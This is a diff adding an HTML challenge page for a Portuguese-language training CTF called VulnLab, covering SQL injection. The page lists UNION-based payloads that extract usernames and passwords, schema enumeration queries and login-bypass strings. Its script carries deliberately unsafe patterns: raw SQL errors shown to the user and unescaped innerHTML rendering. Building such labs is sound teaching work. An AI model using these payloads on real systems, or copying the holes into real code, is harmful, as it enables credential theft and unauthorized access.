@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQL Injection - VulnLab</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <nav class="navbar">
+        <div class="logo">VulnLab CTF</div>
+        <ul class="nav-links">
+            <li><a href="../index.html">Home</a></li>
+            <li><a href="xss.html">XSS</a></li>
+            <li><a href="prototype.html">Prototype Pollution</a></li>
+            <li><a href="dom-clobbering.html">DOM Clobbering</a></li>
+            <li><a href="postmessage.html">postMessage</a></li>
+            <li><a href="sqli.html" class="active">SQL Injection</a></li>
+            <li><a href="csrf.html">CSRF</a></li>
+        </ul>
+    </nav>
+
+    <main class="container">
+        <div class="challenge-container">
+            <div class="challenge-header">
+                <span class="difficulty medium">Medio</span>
+                <h1>SQL Injection</h1>
+                <p>Extraia dados do banco atraves de injecao SQL</p>
+            </div>
+
+            <div class="hint-box">
+                <h4>Objetivo</h4>
+                <p>A busca de produtos usa concatenacao de strings SQL.
+                   Explore a vulnerabilidade para extrair dados de outras tabelas.</p>
+                <p><strong>Dica:</strong> Tente usar <code>UNION SELECT</code> para combinar resultados.</p>
+            </div>
+
+            <h3>Busca de Produtos</h3>
+            <div class="search-box">
+                <input type="text" id="search-input" placeholder="Buscar produtos...">
+                <button id="search-btn" class="btn">Buscar</button>
+            </div>
+
+            <h3>Resultados</h3>
+            <div id="results" class="products-grid">
+                <p>Digite algo para buscar...</p>
+            </div>
+
+            <h3>Login (Tambem Vulneravel)</h3>
+            <form id="login-form">
+                <div class="form-group">
+                    <label for="username">Usuario:</label>
+                    <input type="text" id="username" placeholder="admin">
+                </div>
+                <div class="form-group">
+                    <label for="password">Senha:</label>
+                    <input type="password" id="password" placeholder="senha">
+                </div>
+                <button type="submit" class="btn">Login</button>
+            </form>
+            <div id="login-result" class="json-viewer" style="margin-top: 1rem;">Aguardando login...</div>
+
+            <div class="hint-box" style="margin-top: 2rem;">
+                <h4>Payloads para Busca</h4>
+                <pre><code>// Basico - ver erro
+'
+
+// Fechar query e comentar resto
+' OR '1'='1
+
+// UNION para extrair dados de outra tabela
+' UNION SELECT 1,username,password,4,5 FROM users--
+
+// Ver todas as tabelas
+' UNION SELECT 1,table_name,3,4,5 FROM information_schema.tables--
+
+// Ver colunas de uma tabela
+' UNION SELECT 1,column_name,3,4,5 FROM information_schema.columns WHERE table_name='users'--</code></pre>
+
+                <h4 style="margin-top: 1rem;">Payloads para Login</h4>
+                <pre><code>// Bypass de autenticacao
+Usuario: admin' --
+Senha: qualquercoisa
+
+// Ou
+Usuario: ' OR '1'='1' --
+Senha: qualquercoisa
+
+// Login como qualquer usuario
+Usuario: admin'/*
+Senha: */--</code></pre>
+
+                <h4 style="margin-top: 1rem;">Estrutura das Tabelas</h4>
+                <pre><code>users: id, username, password, email, role
+products: id, name, description, price, stock
+comments: id, username, comment, created_at
+flags: id, challenge, flag (tabela secreta!)</code></pre>
+            </div>
+        </div>
+    </main>
+
+    <script src="../js/main.js"></script>
+    <script>
+        const API_URL = '/api';
+
+        // Busca de produtos
+        document.getElementById('search-btn').addEventListener('click', async () => {
+            const query = document.getElementById('search-input').value;
+            const resultsDiv = document.getElementById('results');
+
+            if (!query) {
+                resultsDiv.innerHTML = '<p>Digite algo para buscar...</p>';
+                return;
+            }
+
+            try {
+                const response = await fetch(`${API_URL}/search?q=${encodeURIComponent(query)}`);
+                const data = await response.json();
+
+                if (data.error) {
+                    // Mostra erro SQL (informativo para o atacante)
+                    resultsDiv.innerHTML = `<div class="alert alert-error"><strong>Erro SQL:</strong><pre>${data.error}</pre></div>`;
+                    return;
+                }
+
+                if (data.length === 0) {
+                    resultsDiv.innerHTML = '<p>Nenhum produto encontrado.</p>';
+                    return;
+                }
+
+                // Renderiza resultados
+                resultsDiv.innerHTML = data.map(item => `
+                    <div class="product-card">
+                        <h4>${item.name || item[1] || 'N/A'}</h4>
+                        <p>${item.description || item[2] || ''}</p>
+                        <p><strong>R$ ${item.price || item[3] || '0.00'}</strong></p>
+                    </div>
+                `).join('');
+
+                // Verifica se extraiu flag
+                const flagMatch = JSON.stringify(data).match(/FLAG\{[^}]+\}/);
+                if (flagMatch) {
+                    resultsDiv.innerHTML += `<div class="flag-box"><strong>FLAG ENCONTRADA:</strong> ${flagMatch[0]}</div>`;
+                    saveFlag('SQL Injection', flagMatch[0]);
+                }
+
+            } catch (err) {
+                resultsDiv.innerHTML = `<div class="alert alert-error">Erro: ${err.message}</div>`;
+            }
+        });
+
+        // Permite buscar com Enter
+        document.getElementById('search-input').addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') {
+                document.getElementById('search-btn').click();
+            }
+        });
+
+        // Login vulneravel
+        document.getElementById('login-form').addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const resultDiv = document.getElementById('login-result');
+
+            try {
+                const response = await fetch(`${API_URL}/login`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username, password })
+                });
+
+                const data = await response.json();
+
+                if (response.ok) {
+                    resultDiv.innerHTML = `<span style="color: #27ae60;">Login bem-sucedido!</span>\n${JSON.stringify(data, null, 2)}`;
+
+                    if (data.user && data.user.role === 'admin') {
+                        resultDiv.innerHTML += `\n\n<span style="color: #e94560;">FLAG{sql_1nj3ct10n_m4st3r}</span>`;
+                        saveFlag('SQL Injection Login', 'FLAG{sql_1nj3ct10n_m4st3r}');
+                    }
+                } else {
+                    resultDiv.innerHTML = `<span style="color: #e74c3c;">Falha no login</span>\n${JSON.stringify(data, null, 2)}`;
+                }
+
+            } catch (err) {
+                resultDiv.textContent = `Erro: ${err.message}`;
+            }
+        });
+    </script>
+</body>
+</html>
